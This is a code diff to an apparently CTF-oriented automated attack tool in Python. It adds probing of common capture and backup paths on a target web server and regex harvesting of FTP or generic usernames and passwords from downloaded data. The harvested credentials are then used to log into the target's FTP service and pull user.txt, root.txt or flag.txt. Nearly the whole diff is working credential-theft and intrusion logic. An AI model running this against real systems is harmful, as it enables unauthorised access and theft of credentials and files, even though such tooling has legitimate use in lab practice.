@@ -13,6 +13,21 @@ from urllib.request import Request, urlopen
 DEFAULT_FLAG_PATTERN = r"(HTB\{[^}]+\}|FLAG\{[^}]+\})"
 HEX_FLAG_PATTERN = r"\b[a-fA-F0-9]{32}\b"
 FTP_TEXT_CANDIDATES = ("flag", "user", "root", "readme", "note", "todo")
+DEFAULT_ARTIFACT_PATHS = [
+    "/data/0",
+    "/data/1",
+    "/data/2",
+    "/data/3",
+    "/data/4",
+    "/data/5",
+    "/capture",
+    "/capture/0",
+    "/download",
+    "/download/0",
+    "/backup",
+    "/backup.pcap",
+    "/capture.pcap",
+]
 
 
 def _join_url(base_url: str, path: str) -> str:
@@ -207,30 +222,49 @@ def ftp_objectives(asset: Dict[str, Any]) -> List[Dict[str, Any]]:
     return results
 
 
-def _extract_ftp_credentials_from_pcap(data: bytes) -> Optional[Dict[str, str]]:
+def _extract_ftp_credentials(data: bytes) -> Optional[Dict[str, str]]:
     text = data.decode("latin-1", errors="ignore")
     users = re.findall(r"USER\s+([^\r\n]+)", text, re.I)
     passwords = re.findall(r"PASS\s+([^\r\n]+)", text, re.I)
     if users and passwords:
         return {"username": users[0].strip(), "password": passwords[0].strip()}
+
+    credential_pairs = re.findall(
+        r"(?:user(?:name)?|login)\s*[:=]\s*([A-Za-z0-9._@-]+).*?(?:pass(?:word)?)\s*[:=]\s*([^\s<>'\"]+)",
+        text,
+        re.I | re.S,
+    )
+    if credential_pairs:
+        username, password = credential_pairs[0]
+        return {"username": username.strip(), "password": password.strip()}
+
     return None
 
 
-def cap_pcap_objectives(asset: Dict[str, Any]) -> List[Dict[str, Any]]:
+def _candidate_artifact_urls(asset: Dict[str, Any]) -> List[str]:
     base_url = asset.get("base_url")
+    urls = list(asset.get("artifact_urls", []))
+    if base_url:
+        for path in asset.get("artifact_paths", DEFAULT_ARTIFACT_PATHS):
+            url = _join_url(base_url, path)
+            if url not in urls:
+                urls.append(url)
+    return urls
+
+
+def artifact_credential_objectives(asset: Dict[str, Any]) -> List[Dict[str, Any]]:
     target = asset.get("ip")
-    if not base_url or not target or 21 not in asset.get("open_ports", []):
+    if not target or not any(port in asset.get("open_ports", []) for port in (21, 22)):
         return []
 
     results: List[Dict[str, Any]] = []
     credentials: Optional[Dict[str, str]] = None
     credential_source = None
-    for idx in range(0, 6):
-        url = _join_url(base_url, f"/data/{idx}")
+    for url in _candidate_artifact_urls(asset)[:40]:
         fetched = _fetch_bytes(url)
         if not fetched["ok"]:
             continue
-        credentials = _extract_ftp_credentials_from_pcap(fetched["body"])
+        credentials = _extract_ftp_credentials(fetched["body"])
         if credentials:
             credential_source = url
             results.append(
@@ -247,49 +281,50 @@ def cap_pcap_objectives(asset: Dict[str, Any]) -> List[Dict[str, Any]]:
     if not credentials:
         return results
 
-    try:
-        with ftplib.FTP() as ftp:
-            ftp.connect(target, 21, timeout=5)
-            ftp.login(credentials["username"], credentials["password"])
+    if 21 in asset.get("open_ports", []):
+        try:
+            with ftplib.FTP() as ftp:
+                ftp.connect(target, 21, timeout=5)
+                ftp.login(credentials["username"], credentials["password"])
+                results.append(
+                    _objective_result(
+                        asset,
+                        "access_proven",
+                        True,
+                        source=f"ftp://{target}/",
+                        evidence=f"ftp_login:{credentials['username']}",
+                    )
+                )
+
+                for name in ("user.txt", "root.txt", "flag.txt"):
+                    buffer = io.BytesIO()
+                    try:
+                        ftp.retrbinary(f"RETR {name}", buffer.write, blocksize=8192)
+                    except ftplib.Error:
+                        continue
+                    body = buffer.getvalue()[:65536].decode("utf-8", errors="replace")
+                    match = re.search(HEX_FLAG_PATTERN, body) or re.search(_flag_pattern(asset), body)
+                    if match:
+                        results.append(
+                            _objective_result(
+                                asset,
+                                "flag_captured",
+                                True,
+                                source=f"ftp://{target}/{name}",
+                                evidence=match.group(0),
+                            )
+                        )
+                        break
+        except (OSError, ftplib.Error) as exc:
             results.append(
                 _objective_result(
                     asset,
                     "access_proven",
-                    True,
-                    source=f"ftp://{target}/",
-                    evidence=f"ftp_login:{credentials['username']}",
+                    False,
+                    source=credential_source or f"ftp://{target}/",
+                    reason=f"ftp_credential_login_failed:{exc}",
                 )
             )
-
-            for name in ("user.txt", "root.txt", "flag.txt"):
-                buffer = io.BytesIO()
-                try:
-                    ftp.retrbinary(f"RETR {name}", buffer.write, blocksize=8192)
-                except ftplib.Error:
-                    continue
-                body = buffer.getvalue()[:65536].decode("utf-8", errors="replace")
-                match = re.search(HEX_FLAG_PATTERN, body) or re.search(_flag_pattern(asset), body)
-                if match:
-                    results.append(
-                        _objective_result(
-                            asset,
-                            "flag_captured",
-                            True,
-                            source=f"ftp://{target}/{name}",
-                            evidence=match.group(0),
-                        )
-                    )
-                    break
-    except (OSError, ftplib.Error) as exc:
-        results.append(
-            _objective_result(
-                asset,
-                "access_proven",
-                False,
-                source=credential_source or f"ftp://{target}/",
-                reason=f"ftp_credential_login_failed:{exc}",
-            )
-        )
 
     return results
 
@@ -297,7 +332,7 @@ def cap_pcap_objectives(asset: Dict[str, Any]) -> List[Dict[str, Any]]:
 def run_objectives(assets: List[Dict[str, Any]]) -> List[Dict[str, Any]]:
     results: List[Dict[str, Any]] = []
     for asset in assets:
-        for objective in (cap_pcap_objectives, ftp_objectives, capture_flag_objective, access_objective, cve_objective):
+        for objective in (artifact_credential_objectives, ftp_objectives, capture_flag_objective, access_objective, cve_objective):
             result = objective(asset)
             if isinstance(result, list):
                 results.extend(result)
